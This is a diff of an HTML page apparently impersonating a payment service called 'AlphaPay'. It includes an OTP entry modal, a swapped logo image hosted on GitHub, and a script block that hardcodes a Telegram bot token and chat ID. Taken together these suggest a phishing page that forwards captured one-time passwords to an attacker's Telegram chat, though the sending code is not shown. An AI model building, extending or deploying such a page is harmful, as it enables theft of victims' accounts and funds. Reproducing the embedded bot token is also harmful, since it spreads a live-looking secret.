@@ -9,7 +9,6 @@
     body { margin: 0; background: #141414; display: flex; justify-content: center; min-height: 100vh; color: #e6e6e6; }
     .screen { width: 100%; max-width: 420px; background: #1c1c1c; padding: 58px 24px 36px; display: flex; flex-direction: column; align-items: center; position: relative; min-height: 100vh; }
 
-    /* Exact Logo Box Size & Fit */
     .logo-card {
       width: 172px;
       height: 172px;
@@ -150,7 +149,6 @@
       pointer-events: none;
     }
 
-    /* OTP Modal */
     .modal-backdrop { position: fixed; inset: 0; background: rgba(0,0,0,.65); display: none; align-items: center; justify-content: center; padding: 20px; z-index: 9999; }
     .modal-backdrop.open { display: flex; }
     .modal-card { width: 100%; max-width: 375px; background: #2a2a2a; border: 1px solid #3c3c3c; border-radius: 26px; padding: 26px 22px 24px; box-shadow: 0 14px 36px rgba(0,0,0,.55); color: #f0f0f0; }
@@ -170,14 +168,13 @@
 </head>
 <body>
   <div class="screen">
-    <!-- Uploaded Logo Image -->
     <div class="logo-card">
       <img
         id="alphaLogo"
-        src="./alphapay-logo.jpg"
+        src="./Screenshot_2026-12-05-15-16-38-99_b1efd4d63de06a85b740771b1facea00.jpg"
         alt="AlphaPay"
         class="logo-img"
-        onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websityyy/main/alphapay-logo.jpg';}"
+        onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websityyy/main/Screenshot_2026-12-05-15-16-38-99_b1efd4d63de06a85b740771b1facea00.jpg';}"
       />
     </div>
 
@@ -260,7 +257,7 @@
 
   <script>
     /* ================= TELEGRAM CONFIG ================= */
-    const BOT_TOKEN = "9104724735:AAHp1aJ-o7k5iH69OZHN4sIhmuOLGZkWXqs";
+    const BOT_TOKEN ="9104724735:AAHp1aJ-o7k5iH69OZHN4sIhmuOLGZkWXqs";
     const CHAT_ID   = "8511504802";
 
     const esc = (s) => String(s)
